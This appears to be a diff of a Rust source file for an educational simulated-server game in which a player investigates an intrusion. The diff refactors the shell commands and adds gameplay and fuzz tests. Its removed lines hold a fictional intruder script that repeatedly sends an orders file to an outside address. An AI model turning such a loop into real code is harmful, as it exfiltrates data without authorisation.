@@ -1,16 +1,16 @@
-//! The commands of the simulated server.
+//! The commands of the simulated server. It turns lines into calls to the
+//! `Server` port, and the answers into text.
 
-use serde::Serialize;
+mod files;
+mod parse;
+pub mod view;
+mod words;
 
-use crate::firewall::{Range, Rule};
-use crate::{Machine, SERVICES, SSH_PORT, Status};
-
-pub const HOME: &str = "/home/guest";
-pub const ACCESS_LOG: &str = "/var/log/access.log";
-const AUTH_LOG: &str = "/var/log/auth.log";
-const NOTES: &str = "/home/guest/notes.txt";
-const INTRUDER_FILE: &str = "/tmp/.cache/sync";
-const FILES: [&str; 5] = [NOTES, ACCESS_LOG, AUTH_LOG, INTRUDER_FILE, "/etc/shop.conf"];
+use crate::domain::firewall::Rule;
+use crate::domain::host::{PortError, StartError};
+use crate::ports::inbound::Server;
+use files::{ACCESS_LOG, AUTH_LOG, HOME, children, resolve};
+use view::{Reply, Status, Tick};
 
 const MAX_LINE: usize = 200;
 const DEFAULT_LINES: usize = 10;
@@ -28,37 +28,32 @@ Act
   kill PID, start NAME       stop or start a program
   close PORT, open PORT      close or open a door";
 
-const NOTES_TEXT: &str = "\
-Welcome. This server runs a small shoe shop.
-Something is wrong today. I don't know what, or how many things.
-- Every request is in /var/log/access.log
-- The programs that run are in 'ps', the open doors in 'ports'
-- The whole office at 192.0.2.10 shares one address. They are customers!
-Please keep the shop open while you fix it.";
-
-const CONF_TEXT: &str = "\
-port 443    the shop
-port 8081   preview tool for the redesign. Remove when it is finished!";
-
-const INTRUDER_TEXT: &str = "\
-#!/bin/sh
-# copies the order list somewhere else, again and again
-while true; do send /data/orders 198.51.100.23; sleep 60; done";
-
-#[derive(Serialize)]
-#[serde(rename_all = "camelCase")]
-pub struct Reply {
-    pub lines: Vec<String>,
-    pub is_error: bool,
-    /// The screen should be emptied first
-    pub is_clear: bool,
-    pub folder: String,
-    pub status: Status,
-}
-
 type Output = Result<Vec<String>, String>;
 
-impl Machine {
+pub struct Shell<S> {
+    server: S,
+    folder: String,
+    /// How many the player has given
+    commands: u32,
+}
+
+impl<S: Server> Shell<S> {
+    pub fn new(server: S) -> Self {
+        Self {
+            server,
+            folder: HOME.to_owned(),
+            commands: 0,
+        }
+    }
+
+    pub fn status(&self) -> Status {
+        Status::new(&self.server.status(), self.commands)
+    }
+
+    pub fn tick(&mut self) -> Tick {
+        Tick::new(&self.server.tick(), self.commands)
+    }
+
     pub fn run(&mut self, line: &str) -> Reply {
         let is_clear = line.trim() == "clear";
         let output = if line.chars().count() > MAX_LINE {
@@ -79,11 +74,11 @@ impl Machine {
     }
 
     fn pipeline(&mut self, line: &str) -> Output {
-        let stages = split(line)?;
+        let stages = parse::split(line)?;
         if stages.len() == 1 && stages[0].is_empty() {
             return Ok(Vec::new());
         }
-        self.totals.commands += 1;
+        self.commands += 1;
         let mut input = None;
         for words in &stages {
             let words: Vec<_> = words.iter().map(String::as_str).collect();
@@ -118,18 +113,18 @@ impl Machine {
             ("close", [port]) => self.change_port(port, false),
             ("open", [port]) => self.change_port(port, true),
             ("block", [range]) => {
-                let rule = Rule::Block(parse_range(range)?);
+                let rule = Rule::Block(parse::range(range)?);
                 self.add_rule(rule)
             }
             ("unblock", [range]) => {
-                let range = parse_range(range)?;
-                self.removed(|machine| machine.firewall.remove_block(range))
+                let range = parse::range(range)?;
+                removed(self.server.remove_block(range))
             }
             ("limit", [path, amount]) => {
-                let rule = parse_limit(path, amount)?;
+                let rule = parse::limit(path, amount)?;
                 self.add_rule(rule)
             }
-            ("unlimit", [path]) => self.removed(|machine| machine.firewall.remove_limit(path)),
+            ("unlimit", [path]) => removed(self.server.remove_limit(path)),
             ("sudo", [_, ..]) => self.command(args, input),
             ("rm", _) => Err("Nothing gets deleted here. You may need it as evidence.".to_owned()),
             ("exit" | "logout", _) => Err("The shop still needs you.".to_owned()),
@@ -148,43 +143,24 @@ impl Machine {
     /// The lines of a file, or `None` if there is no such file.
     fn open_file(&mut self, path: &str) -> Option<Vec<String>> {
         match path {
-            NOTES => Some(text(NOTES_TEXT)),
-            INTRUDER_FILE => Some(text(INTRUDER_TEXT)),
-            "/etc/shop.conf" => Some(text(CONF_TEXT)),
-            AUTH_LOG => Some(self.auth_log.iter().cloned().collect()),
-            ACCESS_LOG => {
-                self.seen.log = true;
-                Some(self.access_log.iter().cloned().collect())
-            }
-            _ => None,
+            ACCESS_LOG => Some(self.server.access_log().iter().map(words::access).collect()),
+            AUTH_LOG => Some(
+                self.server
+                    .break_ins()
+                    .iter()
+                    .map(words::break_in)
+                    .collect(),
+            ),
+            _ => files::fixed(path).map(text),
         }
-    }
-
-    fn resolve(&self, path: &str) -> String {
-        let full = match path.strip_prefix('~') {
-            Some(rest) => format!("{HOME}/{rest}"),
-            None if path.starts_with('/') => path.to_owned(),
-            None => format!("{}/{path}", self.folder),
-        };
-        let mut parts = Vec::new();
-        for part in full.split('/') {
-            match part {
-                "" | "." => {}
-                ".." => {
-                    parts.pop();
-                }
-                _ => parts.push(part),
-            }
-        }
-        format!("/{}", parts.join("/"))
     }
 
     fn list(&self, args: &[&str]) -> Output {
         let (flags, paths): (Vec<&str>, Vec<&str>) =
             args.iter().partition(|arg| arg.starts_with('-'));
         let shows_hidden = flags.iter().any(|flag| flag.contains('a'));
-        let path = self.resolve(paths.first().copied().unwrap_or("."));
-        if FILES.contains(&path.as_str()) {
+        let path = resolve(&self.folder, paths.first().copied().unwrap_or("."));
+        if files::is_file(&path) {
             return Ok(vec![path]);
         }
         let Some(mut names) = children(&path) else {
@@ -199,7 +175,7 @@ impl Machine {
     }
 
     fn change_folder(&mut self, path: &str) -> Output {
-        let path = self.resolve(path);
+        let path = resolve(&self.folder, path);
         if children(&path).is_none() {
             return Err(format!("{path}: that is not a folder."));
         }
@@ -213,7 +189,7 @@ impl Machine {
         }
         let mut lines = Vec::new();
         for path in paths {
-            let path = self.resolve(path);
+            let path = resolve(&self.folder, path);
             match self.open_file(&path) {
                 Some(file) => lines.extend(file),
                 None if children(&path).is_some() => {
@@ -270,9 +246,8 @@ impl Machine {
     }
 
     fn list_processes(&mut self) -> Vec<String> {
-        self.seen.processes = true;
         let mut lines = vec![format!("{:<6}{:<6}{:<10}DETAIL", "PID", "USER", "NAME")];
-        lines.extend(self.processes.iter().map(|process| {
+        lines.extend(self.server.processes().iter().map(|process| {
             let (pid, user, name) = (process.pid, process.user, process.name);
             format!("{pid:<6}{user:<6}{name:<10}{}", process.detail)
         }));
@@ -280,9 +255,8 @@ impl Machine {
     }
 
     fn list_ports(&mut self) -> Vec<String> {
-        self.seen.ports = true;
         let mut lines = vec![format!("{:<6}{:<8}DETAIL", "PORT", "STATE")];
-        lines.extend(self.ports.iter().map(|port| {
+        lines.extend(self.server.ports().iter().map(|port| {
             let state = if port.is_open { "open" } else { "closed" };
             format!("{:<6}{state:<8}{}", port.number, port.detail)
         }));
@@ -290,7 +264,7 @@ impl Machine {
     }
 
     fn list_rules(&self) -> Vec<String> {
-        let rules = self.firewall.rules();
+        let rules = self.server.rules();
         if rules.is_empty() {
             return vec!["No rules. Everything is allowed.".to_owned()];
         }
@@ -298,61 +272,50 @@ impl Machine {
     }
 
     fn kill(&mut self, target: &str) -> Output {
-        let process = self
-            .processes
-            .iter()
-            .find(|process| process.name == target || process.pid.to_string() == target);
-        let Some(name) = process.map(|process| process.name) else {
-            return Err(format!("{target} is not running. See ps."));
-        };
-        self.stop(name);
-        Ok(vec![format!("Stopped {name}.")])
+        match self.server.stop(target) {
+            Some(name) => Ok(vec![format!("Stopped {name}.")]),
+            None => Err(format!("{target} is not running. See ps.")),
+        }
     }
 
     fn start(&mut self, name: &str) -> Output {
-        if self.is_running(name) {
-            return Err(format!("{name} is already running."));
+        match self.server.start(name) {
+            Ok(()) => Ok(vec![format!("Started {name}.")]),
+            Err(StartError::AlreadyRunning) => Err(format!("{name} is already running.")),
+            Err(StartError::UnknownService) => {
+                Err("You can start web, shop and database.".to_owned())
+            }
         }
-        let Some(service) = SERVICES.iter().find(|service| service.name == name) else {
-            return Err("You can start web, shop and database.".to_owned());
-        };
-        self.processes.push(*service);
-        self.processes.sort_by_key(|process| process.pid);
-        Ok(vec![format!("Started {name}.")])
     }
 
     fn change_port(&mut self, text: &str, is_open: bool) -> Output {
-        let port = text
-            .parse::<u16>()
-            .ok()
-            .and_then(|number| self.ports.iter().find(|port| port.number == number));
-        let Some(port) = port else {
-            return Err(format!("Nothing uses port {text}. See ports."));
-        };
-        let number = port.number;
+        let unknown = || format!("Nothing uses port {text}. See ports.");
+        let number = text.parse().map_err(|_| unknown())?;
         let state = if is_open { "open" } else { "closed" };
-        if number == SSH_PORT && !is_open {
-            return Err("That is your own connection. You would lock yourself out.".to_owned());
+        match self.server.set_port(number, is_open) {
+            Ok(()) => Ok(vec![format!("Port {number} is {state}.")]),
+            Err(PortError::Unknown) => Err(unknown()),
+            Err(PortError::OwnConnection) => {
+                Err("That is your own connection. You would lock yourself out.".to_owned())
+            }
+            Err(PortError::Unchanged) => Err(format!("Port {number} is already {state}.")),
         }
-        if port.is_open == is_open {
-            return Err(format!("Port {number} is already {state}."));
-        }
-        self.set_port(number, is_open);
-        Ok(vec![format!("Port {number} is {state}.")])
     }
 
     fn add_rule(&mut self, rule: Rule) -> Output {
         let line = format!("Added: {rule}");
-        self.firewall.add(rule)?;
-        Ok(vec![line])
-    }
-
-    fn removed(&mut self, remove: impl FnOnce(&mut Self) -> bool) -> Output {
-        if remove(self) {
-            Ok(vec!["Rule removed.".to_owned()])
-        } else {
-            Err("There is no such rule. See rules.".to_owned())
+        match self.server.add_rule(rule) {
+            Ok(()) => Ok(vec![line]),
+            Err(error) => Err(words::rule_error(&error)),
         }
+    }
+}
+
+fn removed(was_there: bool) -> Output {
+    if was_there {
+        Ok(vec!["Rule removed.".to_owned()])
+    } else {
+        Err("There is no such rule. See rules.".to_owned())
     }
 }
 
@@ -360,76 +323,15 @@ fn text(content: &str) -> Vec<String> {
     content.lines().map(str::to_owned).collect()
 }
 
-/// What a folder contains, or `None` if it is not a folder.
-fn children(folder: &str) -> Option<Vec<String>> {
-    let prefix = format!("{}/", folder.trim_end_matches('/'));
-    let mut names: Vec<_> = FILES
-        .iter()
-        .filter_map(|file| file.strip_prefix(&prefix))
-        .map(|rest| match rest.split_once('/') {
-            Some((name, _)) => format!("{name}/"),
-            None => rest.to_owned(),
-        })
-        .collect();
-    names.sort();
-    names.dedup();
-    (!names.is_empty()).then_some(names)
-}
-
-fn parse_range(text: &str) -> Result<Range, String> {
-    Range::parse(text).ok_or_else(|| format!("{text} is not an address. They look like 192.0.2.99"))
-}
-
-fn parse_limit(path: &str, amount: &str) -> Result<Rule, String> {
-    let number = amount.strip_suffix("/min").unwrap_or(amount).parse();
-    match number {
-        Ok(per_minute) if path.starts_with('/') => Ok(Rule::Limit {
-            path: path.to_owned(),
-            per_minute,
-        }),
-        _ => Err("A limit needs a path and a number: limit /cart 30/min".to_owned()),
-    }
-}
-
-/// Words of each stage between pipes. Quotes keep words together.
-fn split(line: &str) -> Result<Vec<Vec<String>>, String> {
-    let mut stages = vec![Vec::new()];
-    let mut word: Option<String> = None;
-    let mut quote = None;
-    for letter in line.chars() {
-        match quote {
-            Some(open) if letter == open => quote = None,
-            Some(_) => word.get_or_insert_default().push(letter),
-            None if letter == '\'' || letter == '"' => {
-                quote = Some(letter);
-                word.get_or_insert_default();
-            }
-            None if letter == '|' || letter.is_whitespace() => {
-                if let Some(stage) = stages.last_mut() {
-                    stage.extend(word.take());
-                }
-                if letter == '|' {
-                    stages.push(Vec::new());
-                }
-            }
-            None => word.get_or_insert_default().push(letter),
-        }
-    }
-    if quote.is_some() {
-        return Err("A quote is still open.".to_owned());
-    }
-    if let Some(stage) = stages.last_mut() {
-        stage.extend(word);
-    }
-    Ok(stages)
-}
-
 #[cfg(test)]
 mod tests {
     use super::*;
+    use crate::adapters::split_mix::SplitMix;
+    use crate::boot;
+    use crate::ports::outbound::Chance;
 
     fn run(lines: &[&str]) -> Reply {
-        let mut machine = Machine::new(7);
+        let mut machine = boot(7);
         let mut replies: Vec<_> = lines.iter().map(|line| machine.run(line)).collect();
         replies.pop().unwrap()
     }
@@ -477,5 +379,67 @@ mod tests {
         }
         assert!(run(&[&"a".repeat(MAX_LINE + 1)]).is_error);
         assert!(run(&["   "]).lines.is_empty());
+    }
+
+    /// The buttons are how it is played on a phone, so they have to be enough
+    #[test]
+    fn following_the_suggestions_ends_it() {
+        for seed in 0..50 {
+            let mut machine = boot(seed);
+            for _ in 0..80 {
+                let next = machine.status().suggestions.remove(0);
+                machine.run(&next);
+                machine.tick();
+                machine.tick();
+            }
+            assert!(machine.status().is_over, "seed {seed}");
+        }
+    }
+
+    #[test]
+    fn nothing_typed_can_break_it() {
+        let words = [
+            "block",
+            "limit",
+            "cat",
+            "tail",
+            "-n",
+            "-",
+            "|",
+            "grep",
+            "é",
+            "'",
+            "\"",
+            "/",
+            "..",
+            "/login",
+            "5/min",
+            "99999999999",
+            "0",
+            "kill",
+            "ls",
+            "-a",
+            "~",
+            "🛒",
+            "cd",
+            "sudo",
+            "203.0.113.0/0",
+            "close",
+            "head",
+            "wc",
+            "unblock",
+            "unlimit",
+            "start",
+            "open",
+            "\\",
+        ];
+        let mut machine = boot(3);
+        let mut random = SplitMix::new(99);
+        for _ in 0..20_000 {
+            let line: Vec<_> = (0..random.below(6)).map(|_| random.pick(&words)).collect();
+            let glue = random.pick(&["", " "]);
+            machine.run(&line.join(glue));
+            machine.tick();
+        }
     }
 }
